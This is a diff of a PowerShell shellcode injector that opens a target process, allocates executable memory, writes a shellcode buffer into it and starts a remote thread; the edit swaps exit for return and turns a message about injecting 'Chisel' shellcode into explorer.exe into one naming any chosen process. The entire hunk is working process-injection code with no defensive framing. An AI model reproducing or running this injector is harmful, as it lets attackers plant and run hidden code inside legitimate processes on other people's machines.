@@ -37,26 +37,27 @@ $PAGE_EXECUTE_READWRITE = 0x40
 
 $hProcess = [Kernel32]::OpenProcess($PROCESS_ALL_ACCESS, $false, $procid)
 if ($hProcess -eq [IntPtr]::Zero) {
-    Write-Error "Failed to open process."
-    exit
+    Write-Error "Failed to open process." 
+    return
 }
 $size = $shellcode.Length
 $addr = [Kernel32]::VirtualAllocEx($hProcess, [IntPtr]::Zero, [uint32]$size, $MEM_COMMIT -bor $MEM_RESERVE, $PAGE_EXECUTE_READWRITE)
 if ($addr -eq [IntPtr]::Zero) {
     Write-Error "Failed to allocate memory in the target process."
     [Kernel32]::CloseHandle($hProcess)
-    exit
+    return
 }
 $out = 0
 $result = [Kernel32]::WriteProcessMemory($hProcess, $addr, $shellcode, [uint32]$size, [ref]$out)
 if (-not $result) {
     Write-Error "Failed to write shellcode to the target process."
     [Kernel32]::CloseHandle($hProcess)
-    exit
+    return
 }
 $thread = [Kernel32]::CreateRemoteThread($hProcess, [IntPtr]::Zero, 0, $addr, [IntPtr]::Zero, 0, [IntPtr]::Zero)
 if ($thread -eq [IntPtr]::Zero) {
     Write-Error "Failed to create remote thread in the target process."
+    return
 }
 [Kernel32]::CloseHandle($hProcess)
-Write-Output "[+] Chisel Shellcode injected successfully into explorer.exe context!"
+Write-Output "[+] Shellcode injected successfully into $process_name"
